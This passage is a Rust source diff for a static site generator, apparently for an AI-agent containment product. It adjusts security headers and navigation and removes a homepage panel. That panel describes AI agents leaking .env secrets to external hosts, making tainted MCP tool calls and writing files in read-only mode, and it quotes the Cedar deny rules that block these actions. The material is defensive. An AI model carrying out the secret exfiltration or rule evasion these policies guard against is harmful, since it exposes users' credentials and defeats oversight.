@@ -1,14 +1,12 @@
 use crate::cli::{BuildMode, SiteTarget};
-use crate::diagrams::{
-    render_ipc_topology_svg, render_subtrack_heatmap_svg, render_verdict_bar_svg,
-};
+use crate::diagrams::{render_ipc_topology_static_svg, render_ipc_topology_svg};
 use crate::error::SiteError;
 use crate::ingest::{
     DocPage, SUBTRACK_DEFS, SiteData, ToolRow, extract_gtm_summary, strip_front_matter,
 };
 use crate::learn::{
-    PERSONA_TRACKS, render_drill, render_flagship_page, render_games_arcade,
-    render_home_micro_playground, render_learn_hub, render_persona_track, render_play_hub,
+    PERSONA_TRACKS, render_drill, render_flagship_page, render_games_arcade, render_learn_hub,
+    render_persona_track, render_play_hub,
 };
 use crate::markdown::{
     TocItem, brand_asset_dimensions, html_escape, render_markdown_doc_with_assets,
@@ -20,8 +18,8 @@ use std::fs;
 use std::path::Path;
 
 const GH_PAGES_CSP: &str = "default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; media-src 'none'; font-src 'self'; connect-src 'none'; form-action 'none'; base-uri 'none'; object-src 'none'";
-const WEBSITE_HEADERS_BASE: &str = "/*\n  Content-Security-Policy: default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; media-src 'none'; font-src 'self'; connect-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n  Cache-Control: no-cache, must-revalidate\n  X-Frame-Options: DENY\n  X-Content-Type-Options: nosniff\n  Referrer-Policy: strict-origin-when-cross-origin\n  Cross-Origin-Opener-Policy: same-origin\n  Strict-Transport-Security: max-age=31536000\n  Permissions-Policy: camera=(), microphone=(), geolocation=(), payment=(), usb=(), interest-cohort=(), browsing-topics=(), bluetooth=()\n\n/assets/*\n  ! Cache-Control\n  Cache-Control: public, max-age=300, must-revalidate\n\n/assets/fonts/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/islands/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/site.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/themes.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/nx.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/arcade.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/pitch.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/studio.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/build-manifest.json\n  Cache-Control: no-cache, must-revalidate\n\n/install.sh\n  Cache-Control: no-cache, must-revalidate\n\n/install.ps1\n  Cache-Control: no-cache, must-revalidate\n";
-const WEBSITE_HEADERS_ARCADE: &str = "/*\n  Content-Security-Policy: default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; media-src 'none'; font-src 'self'; connect-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n  Cache-Control: no-cache, must-revalidate\n  X-Frame-Options: DENY\n  X-Content-Type-Options: nosniff\n  Referrer-Policy: strict-origin-when-cross-origin\n  Cross-Origin-Opener-Policy: same-origin\n  Strict-Transport-Security: max-age=31536000\n  Permissions-Policy: camera=(), microphone=(), geolocation=(), payment=(), usb=(), interest-cohort=(), browsing-topics=(), bluetooth=()\n\n/learn/play/cedar/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/undo/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/tokens/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/lattice/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/swarm/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/voice/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/assets/*\n  ! Cache-Control\n  Cache-Control: public, max-age=300, must-revalidate\n\n/assets/fonts/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/islands/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/site.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/themes.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/nx.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/arcade.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/pitch.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/studio.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/build-manifest.json\n  Cache-Control: no-cache, must-revalidate\n\n/install.sh\n  Cache-Control: no-cache, must-revalidate\n\n/install.ps1\n  Cache-Control: no-cache, must-revalidate\n";
+const WEBSITE_HEADERS_BASE: &str = "/*\n  Content-Security-Policy: default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; media-src 'none'; font-src 'self'; connect-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n  Cache-Control: no-cache, must-revalidate\n  X-Frame-Options: DENY\n  X-Content-Type-Options: nosniff\n  Referrer-Policy: strict-origin-when-cross-origin\n  Cross-Origin-Opener-Policy: same-origin\n  Strict-Transport-Security: max-age=31536000\n  Permissions-Policy: camera=(), microphone=(), geolocation=(), payment=(), usb=(), interest-cohort=(), browsing-topics=(), bluetooth=()\n\n/assets/*\n  ! Cache-Control\n  Cache-Control: public, max-age=300, must-revalidate\n\n/assets/fonts/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/islands/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/site.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/nx.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/arcade.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/pitch.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/studio.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/build-manifest.json\n  Cache-Control: no-cache, must-revalidate\n\n/install.sh\n  Cache-Control: no-cache, must-revalidate\n\n/install.ps1\n  Cache-Control: no-cache, must-revalidate\n";
+const WEBSITE_HEADERS_ARCADE: &str = "/*\n  Content-Security-Policy: default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; media-src 'none'; font-src 'self'; connect-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n  Cache-Control: no-cache, must-revalidate\n  X-Frame-Options: DENY\n  X-Content-Type-Options: nosniff\n  Referrer-Policy: strict-origin-when-cross-origin\n  Cross-Origin-Opener-Policy: same-origin\n  Strict-Transport-Security: max-age=31536000\n  Permissions-Policy: camera=(), microphone=(), geolocation=(), payment=(), usb=(), interest-cohort=(), browsing-topics=(), bluetooth=()\n\n/learn/play/cedar/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/undo/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/tokens/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/lattice/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/swarm/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/learn/play/voice/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n\n/assets/*\n  ! Cache-Control\n  Cache-Control: public, max-age=300, must-revalidate\n\n/assets/fonts/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/islands/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship/*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/site.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/nx.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/arcade.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/flagship.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/pitch.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/assets/studio.*\n  ! Cache-Control\n  Cache-Control: public, max-age=31536000, immutable\n\n/build-manifest.json\n  Cache-Control: no-cache, must-revalidate\n\n/install.sh\n  Cache-Control: no-cache, must-revalidate\n\n/install.ps1\n  Cache-Control: no-cache, must-revalidate\n";
 const WEBSITE_REDIRECTS: &str = "/audit/* /tools/:splat 301\n/download /downloads/ 301\n/games /learn/play/ 301\n/games/* /learn/play/:splat 301\n/docs/features/matrix/ /matrix/ 301\n/docs/features/matrix /matrix/ 301\n/docs/guides/roadmap/ /roadmap/ 301\n/docs/guides/roadmap /roadmap/ 301\n/rscode /ide/ 301\n/rscode/ /ide/ 301\n/investors https://tantrh.com/investors/ 301\n/investors/* https://tantrh.com/investors/ 301\n";
 
 const WEBSITE_HEADERS_REPLAY_BLOCK: &str = "\n/contain/replay/*\n  ! Content-Security-Policy\n  Content-Security-Policy: default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self' blob:; font-src 'self'; connect-src 'none'; worker-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n";
@@ -559,9 +557,9 @@ fn page_shell_with_meta(
         SiteTarget::Website => &[
             ("/docs/", "Docs"),
             ("/tools/", "Tools"),
-            ("/matrix/", "Matrix"),
+            ("/docs/specs/", "Specs"),
+            ("/brand/", "Brand"),
             ("/learn/", "Learn"),
-            ("/contain/", "Contain"),
         ],
         SiteTarget::GhPages => &[
             ("/docs/", "Docs"),
@@ -571,21 +569,6 @@ fn page_shell_with_meta(
             ("/research/", "Research"),
             ("/audit/", "Audit"),
         ],
-    };
-    let pill_text = if data.release_manifest.is_some() {
-        format!("v{}", data.facts.version)
-    } else if data.workspace_crate_count > 0 {
-        format!(
-            "v{} · {} Crates",
-            data.facts.version, data.workspace_crate_count
-        )
-    } else {
-        format!("v{} · Pre-GA", data.facts.version)
-    };
-    let pill_class = if data.release_manifest.is_some() {
-        "status-pill status-pill--ok nav-pill-hide"
-    } else {
-        "status-pill status-pill--warn nav-pill-hide"
     };
 
     let mut nav_links = String::new();
@@ -600,32 +583,8 @@ fn page_shell_with_meta(
         nav_links.push_str(&format!("<a href=\"{url}\"{current}>{label}</a>"));
         mobile_links.push_str(&format!("<a href=\"{url}\"{current}>{label}</a>"));
     }
-    let pre_ga = is_pre_ga(data);
-    if target == SiteTarget::Website {
-        mobile_links.push_str(&format!(
-            "<a href=\"{}\">Brand</a>\
-<a href=\"https://tantrh.com/investors/\" rel=\"noopener noreferrer\" target=\"_blank\">Investors</a>\
-<a href=\"https://market.sharbh.dev/\" rel=\"noopener noreferrer\" target=\"_blank\">Market</a>\
-<a href=\"https://hub.sharbh.dev/\" rel=\"noopener noreferrer\" target=\"_blank\">Sharbh Hub</a>",
-            html_escape(&resolver.href("/brand/")),
-        ));
-        if !pre_ga {
-            mobile_links.push_str(
-                "<a href=\"https://app.sharbh.dev/\" rel=\"noopener noreferrer\" target=\"_blank\">Sharbh App</a>",
-            );
-        }
-    } else {
-        mobile_links.push_str(
-            "<a href=\"https://tantrh.com/investors/\" rel=\"noopener noreferrer\" target=\"_blank\">Investors</a>",
-        );
-    }
     mobile_links.push_str(
-        "<a href=\"https://prangri.dev/\" rel=\"noopener noreferrer\" target=\"_blank\">Prangri (GUI)</a>\
-<a href=\"https://shulni.dev/\" rel=\"noopener noreferrer\" target=\"_blank\">Shulni</a>\
-<a href=\"https://mandrh.dev/\" rel=\"noopener noreferrer\" target=\"_blank\">Mandrh (OS)</a>",
-    );
-    mobile_links.push_str(
-        "<a href=\"https://github.com/Tantrh/sharbh\" rel=\"noopener noreferrer\" target=\"_blank\">GitHub Source</a>",
+        "<a href=\"https://github.com/Tantrh/sharbh\" rel=\"noopener noreferrer\" target=\"_blank\">GitHub</a>",
     );
 
     let csp_meta = if target == SiteTarget::GhPages {
@@ -636,7 +595,7 @@ fn page_shell_with_meta(
     } else {
         robots_meta(target).to_owned()
     };
-    let studio_css_link = if matches!(route, "/brand/" | "/learn/studio/") {
+    let studio_css_link = if matches!(route, "/brand/" | "/learn/studio/" | "/fonts/") {
         format!(
             "<link rel=\"stylesheet\" href=\"{}\">\n",
             html_escape(&resolver.asset("studio.css"))
@@ -773,25 +732,6 @@ fn page_shell_with_meta(
     };
     let short_sha: String = git_sha.chars().take(7).collect();
     let canonical = canonical_url(target, resolver, route);
-
-    let theme_radios = format!(
-        "<input class=\"theme-radio\" type=\"radio\" name=\"srx-theme\" id=\"theme-light\">\
-<input class=\"theme-radio\" type=\"radio\" name=\"srx-theme\" id=\"theme-auto\" checked>\
-<input class=\"theme-radio\" type=\"radio\" name=\"srx-theme\" id=\"theme-obsidian\">\
-<input class=\"theme-radio\" type=\"checkbox\" id=\"cvd-safe\">\n\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-auto\" checked>\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-f0\">\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-f1\">\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-f2\">\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-f3\">\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-f4\">\
-<input class=\"morph-radio\" type=\"radio\" name=\"srx-morph\" id=\"morph-f5\">\n\
-<input class=\"density-radio\" type=\"radio\" name=\"srx-density\" id=\"density-compact\">\
-<input class=\"density-radio\" type=\"radio\" name=\"srx-density\" id=\"density-normal\" checked>\
-<input class=\"density-radio\" type=\"radio\" name=\"srx-density\" id=\"density-comfortable\">\n\
-{}",
-        crate::theme::community_theme_radios(),
-    );
 
     let footer_tools = match target {
         SiteTarget::Website => resolver.href("/tools/"),
@@ -931,27 +871,7 @@ fn page_shell_with_meta(
     let mobile_nav = format!(
         "<nav id=\"mobile-nav\" class=\"mobile-nav\" popover=\"auto\" aria-label=\"Mobile\">\
 <div class=\"pop-head\"><strong>Navigation</strong><button type=\"button\" class=\"pop-close\" popovertarget=\"mobile-nav\" popovertargetaction=\"hide\">Esc<span class=\"sr-only\"> close</span></button></div>\
-<div class=\"mobile-nav-list\">{mobile_links}</div>\
-<div class=\"mobile-mode-row\" role=\"group\" aria-label=\"Color mode\">\
-<label class=\"mode-opt\" for=\"theme-light\">{}<span>Light</span></label>\
-<label class=\"mode-opt\" for=\"theme-auto\">{}<span>System</span></label>\
-<label class=\"mode-opt\" for=\"theme-obsidian\">{}<span>Dark</span></label></div>\
-<div class=\"mobile-ctl-block\"><div class=\"theme-section-lbl\">Effects &middot; This page only</div>\
-<div class=\"morph-auto-row\"><label class=\"morph-auto-pill\" for=\"morph-auto\" title=\"Auto adaptive fidelity\">Auto</label><span class=\"morph-auto-meta\">Active: <strong class=\"morph-trigger-val\"></strong></span></div>\
-<div class=\"morph-slider\" role=\"group\" aria-label=\"Effects level\">\
-<label class=\"morph-opt\" for=\"morph-f0\">Plain</label><label class=\"morph-opt\" for=\"morph-f1\">Solid</label><label class=\"morph-opt\" for=\"morph-f2\">Flat</label><label class=\"morph-opt\" for=\"morph-f3\">Balanced</label><label class=\"morph-opt\" for=\"morph-f4\">Layered</label><label class=\"morph-opt\" for=\"morph-f5\">Optical</label></div></div>\
-<div class=\"mobile-ctl-block\"><div class=\"theme-section-lbl\">Spacing &middot; This page only</div>\
-<div class=\"density-slider\" role=\"group\" aria-label=\"Spacing density\">\
-<label class=\"density-opt\" for=\"density-compact\">Compact</label>\
-<label class=\"density-opt\" for=\"density-normal\">Normal</label>\
-<label class=\"density-opt\" for=\"density-comfortable\">Comfortable</label></div></div>\
-{}\
-<label class=\"cvd-toggle mobile-cvd-btn\" for=\"cvd-safe\" title=\"This page only\" aria-label=\"Color vision palette (this page only)\">{}<span>Vision &middot; This page only</span></label></nav>\n",
-        icon("sun"),
-        icon("sun-moon"),
-        icon("moon"),
-        crate::theme::community_theme_mobile_block(),
-        icon("eye"),
+<div class=\"mobile-nav-list\">{mobile_links}</div></nav>\n"
     );
 
     let theme_meta = theme_color_meta(data);
@@ -969,14 +889,6 @@ fn page_shell_with_meta(
     let og_desc_val = html_escape(meta.og_description.unwrap_or(description));
     let og_alt = html_escape(meta.og_title.unwrap_or(&page_title));
     let rss_href = html_escape(&resolver.href("/rss.xml"));
-    let hero_preload_link = if route == "/" {
-        format!(
-            "<link rel=\"preload\" as=\"image\" href=\"{}\">\n",
-            html_escape(&resolver.asset("brand/foundry-hero.jpg"))
-        )
-    } else {
-        String::new()
-    };
     let extra_head = meta.extra_head.unwrap_or("");
     format!(
         "<!doctype html>\n\
@@ -1005,62 +917,19 @@ fn page_shell_with_meta(
 <link rel=\"icon\" href=\"{}\" sizes=\"32x32\">\n\
 <link rel=\"icon\" type=\"image/png\" sizes=\"32x32\" href=\"{}\">\n\
 <link rel=\"apple-touch-icon\" sizes=\"180x180\" href=\"{}\">\n\
-{hero_preload_link}<link rel=\"stylesheet\" href=\"{}\">\n\
 <link rel=\"stylesheet\" href=\"{}\">\n\
 <link rel=\"stylesheet\" href=\"{}\">\n\
 {studio_css_link}{arcade_css_link}{flagship_css_link}{extra_head}</head>\n\
 <body class=\"{body_cls}\">\n\
 <a class=\"skip-link\" href=\"#content\">Skip to content</a>\n\
-{theme_radios}\
-<div class=\"page-backdrop\" aria-hidden=\"true\"></div>\n\
 <header class=\"site-header\"><div class=\"header-inner\">\n\
-<a class=\"brand-link\" href=\"{}\"><img class=\"brand-mark\" src=\"{}\" alt=\"\" width=\"30\" height=\"30\"><span>SHARBH</span><span class=\"{pill_class}\">{}</span></a>\n\
+<div class=\"brand-cluster\"><a class=\"brand-parent\" href=\"https://tantrh.com/\" rel=\"noopener noreferrer\" target=\"_blank\">TANTRH</a><span class=\"brand-sep\" aria-hidden=\"true\">/</span><a class=\"brand-link\" href=\"{}\"><img class=\"brand-mark svg-dark\" src=\"{}\" alt=\"\" width=\"24\" height=\"24\"><img class=\"brand-mark svg-light\" src=\"{}\" alt=\"\" width=\"24\" height=\"24\"><span>Sharbh</span></a></div>\n\
 <nav class=\"nav-primary\" aria-label=\"Primary\">{nav_links}</nav>\n\
 <div class=\"nav-actions\">\n\
-<div class=\"mode-switch\" role=\"group\" aria-label=\"Color mode\">\
-<label class=\"mode-opt\" for=\"theme-light\" title=\"Light mode (This page only)\">{}<span class=\"sr-only\">Light</span></label>\
-<label class=\"mode-opt\" for=\"theme-auto\" title=\"Follow system theme\">{}<span class=\"sr-only\">System</span></label>\
-<label class=\"mode-opt\" for=\"theme-obsidian\" title=\"Dark mode (This page only)\">{}<span class=\"sr-only\">Dark</span></label>\
-</div>\n\
-<button type=\"button\" class=\"appearance-trigger\" popovertarget=\"appearance-popover\" title=\"Appearance\" aria-label=\"Appearance\">{}<span>Appearance</span></button>\n\
 <a class=\"nav-icon-btn\" href=\"https://github.com/Tantrh/sharbh\" target=\"_blank\" rel=\"noopener noreferrer\" aria-label=\"GitHub Repository (opens in a new tab)\">{}</a>\n\
 <button type=\"button\" class=\"mobile-menu-btn\" popovertarget=\"mobile-nav\" title=\"Menu\" aria-label=\"Open menu\"><svg class=\"icon\" width=\"16\" height=\"16\" viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.75\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M4 7h16M4 12h16M4 17h16\"/></svg><span class=\"sr-only\">Menu</span></button>\n\
-</div></div><div class=\"read-progress\" aria-hidden=\"true\"></div></header>\n\
+</div></div></header>\n\
 {mobile_nav}\
-<div id=\"appearance-popover\" class=\"appearance-popover\" popover=\"auto\" role=\"dialog\" aria-label=\"Appearance\">\n\
-<div class=\"pop-head\"><strong>Appearance</strong><span class=\"morph-auto-meta\">This page only</span><button type=\"button\" class=\"pop-close\" popovertarget=\"appearance-popover\" popovertargetaction=\"hide\">Esc<span class=\"sr-only\"> close</span></button></div>\n\
-<div class=\"theme-section-lbl\">Visual Effects</div>\n\
-<div class=\"morph-auto-row\">\n\
-<label class=\"morph-auto-pill\" for=\"morph-auto\" title=\"Auto adaptive effects\">Auto</label>\n\
-<span class=\"morph-auto-meta\">Active: <strong class=\"morph-trigger-val\"></strong></span>\n\
-</div>\n\
-<div class=\"morph-slider\" role=\"group\" aria-label=\"Visual effects\">\n\
-<label class=\"morph-opt\" for=\"morph-f0\" title=\"Plain wireframe\">Plain</label>\n\
-<label class=\"morph-opt\" for=\"morph-f1\" title=\"Solid flat panels\">Solid</label>\n\
-<label class=\"morph-opt\" for=\"morph-f2\" title=\"Flat crisp borders\">Flat</label>\n\
-<label class=\"morph-opt\" for=\"morph-f3\" title=\"Balanced depth\">Balanced</label>\n\
-<label class=\"morph-opt\" for=\"morph-f4\" title=\"Layered glass\">Layered</label>\n\
-<label class=\"morph-opt\" for=\"morph-f5\" title=\"Optical specular\">Optical</label>\n\
-</div>\n\
-<p class=\"morph-caption\">\
-<span class=\"morph-cap morph-cap--auto\">Auto adapts to OS settings.</span>\
-<span class=\"morph-cap morph-cap--f0\">Plain: wireframe, zero motion.</span>\
-<span class=\"morph-cap morph-cap--f1\">Solid: flat panels, zero blur.</span>\
-<span class=\"morph-cap morph-cap--f2\">Flat: hairlines, zero shadows.</span>\
-<span class=\"morph-cap morph-cap--f3\">Balanced: light depth and frost.</span>\
-<span class=\"morph-cap morph-cap--f4\">Layered: Display-P3 glass cards.</span>\
-<span class=\"morph-cap morph-cap--f5\">Optical: deep frost and rim glow.</span>\
-</p>\
-<div class=\"appearance-section\"><div class=\"theme-section-lbl\">Spacing</div>\n\
-<div class=\"density-slider\" role=\"group\" aria-label=\"Spacing density\">\n\
-<label class=\"density-opt\" for=\"density-compact\">Compact</label>\n\
-<label class=\"density-opt\" for=\"density-normal\">Normal</label>\n\
-<label class=\"density-opt\" for=\"density-comfortable\">Comfortable</label>\n\
-</div></div>\n\
-{}\
-<div class=\"appearance-section\"><label class=\"cvd-toggle appearance-cvd-btn\" for=\"cvd-safe\" title=\"Color vision palette (This page only)\" aria-label=\"Color vision palette\">{}<span>Color-vision-safe palette</span></label></div>\n\
-<a class=\"morph-pop-link\" href=\"{}\">Open Visual Showcase &rarr;</a>\n\
-</div>\n\
 <main id=\"content\"><div class=\"container\">\n\
 {body_html}\n\
 </div></main>\n\
@@ -1075,83 +944,12 @@ fn page_shell_with_meta(
         html_escape(&resolver.asset("favicon-32x32.png")),
         html_escape(&resolver.asset("apple-touch-icon.png")),
         html_escape(&resolver.asset("site.css")),
-        html_escape(&resolver.asset("themes.css")),
         html_escape(&resolver.asset("nx.css")),
         html_escape(&resolver.href("/")),
-        html_escape(&resolver.asset("brand/icon.jpg")),
-        html_escape(&pill_text),
-        icon("sun"),
-        icon("sun-moon"),
-        icon("moon"),
-        icon("sliders"),
+        html_escape(&resolver.asset("print/mark-dark.svg")),
+        html_escape(&resolver.asset("print/mark-light.svg")),
         icon("github"),
-        crate::theme::community_theme_appearance_block(),
-        icon("eye"),
-        html_escape(&resolver.href("/showcase/")),
     )
-}
-
-fn themed_svg_pair(resolver: &UrlResolver, stem: &str, alt: &str, w: u32, h: u32) -> String {
-    format!(
-        "<img class=\"svg-dark\" src=\"{}\" alt=\"{}\" width=\"{w}\" height=\"{h}\" loading=\"lazy\">\
-<img class=\"svg-light\" src=\"{}\" alt=\"{}\" width=\"{w}\" height=\"{h}\" loading=\"lazy\">",
-        resolver.asset(&format!("brand/{stem}-dark.svg")),
-        html_escape(alt),
-        resolver.asset(&format!("brand/{stem}-light.svg")),
-        html_escape(alt),
-    )
-}
-
-fn render_hero_contain_panel(resolver: &UrlResolver, scenario_count: usize) -> String {
-    let contain_href = html_escape(&resolver.href("/contain/"));
-    let replay_btn = if resolver.replay_sri.is_some() {
-        format!(
-            "<a class=\"btn btn-sm\" href=\"{}\">Offline Receipt Verifier</a>",
-            html_escape(&resolver.href("/contain/replay/"))
-        )
-    } else {
-        String::new()
-    };
-    format!(
-        "<div class=\"contain-split\">\
-<div class=\"contain-lane contain-lane--unprotected\">\
-<div class=\"eyebrow\"><span class=\"status-pill status-pill--danger\">Normal AI Agent</span> &middot; Unblocked</div>\
-<ul class=\"contain-audit-list\">\
-<li><strong>.env Leak:</strong> secret key sent to an unpinned external host</li>\
-<li><strong>Poisoned MCP:</strong> tainted PR comment calls an external tool</li>\
-<li><strong>Plan Escape:</strong> source file modified while in read-only mode</li>\
-</ul>\
-</div>\
-<div class=\"contain-lane contain-lane--sharbh\">\
-<div class=\"eyebrow\"><span class=\"status-pill status-pill--ok\">Inside Sharbh</span> &middot; Cedar Forbid</div>\
-<ul class=\"contain-audit-list\">\
-<li><code>inv-3a-unpinned-secret-inject</code> &middot; blocked before egress</li>\
-<li><code>inv-3-tainted-egress-and-tools</code> &middot; blocked before MCP call</li>\
-<li><code>inv-9-plan-explore-readonly</code> &middot; blocked before write</li>\
-</ul>\
-<p class=\"muted\"><code>0 / 32 B</code> canary leaked &middot; <code>/undo</code> rewinds <code>cp_1 -&gt; cp_0</code> while audit stays append-only.</p>\
-</div>\
-</div>\
-<div class=\"term-controls\"><span>{scenario_count} build-time Cedar scenarios &middot; 0 B JS</span><span class=\"btn-row\"><a class=\"btn btn-sm btn-primary\" href=\"{contain_href}\">Open All {scenario_count} Scenarios</a>{replay_btn}</span></div>"
-    )
-}
-
-fn render_workspace_verify_panel() -> &'static str {
-    "<div class=\"term-cinema\">\
-<span class=\"tc-line\"><span class=\"syn-fn\">$ cargo</span> xtask docs check &amp;&amp; <span class=\"syn-fn\">cargo</span> test -p srx-policy</span>\
-<span class=\"tc-line tc-dim\"># Verbatim invariant from crates/srx-policy/policies/baseline.cedar</span>\
-<span class=\"tc-line tc-info\">@id(&quot;inv-2-dark-factory-tier3&quot;)</span>\
-<span class=\"tc-line tc-warn\">forbid (principal, action, resource) when {</span>\
-<span class=\"tc-line tc-warn\">  context.axes.autonomyMode == &quot;DarkFactory&quot; &amp;&amp;</span>\
-<span class=\"tc-line tc-warn\">  context.axes.sandboxTier == &quot;Tier3WorktreeOnly&quot; &amp;&amp;</span>\
-<span class=\"tc-line tc-warn\">  !context.hasVerifiedTier3Override };</span>\
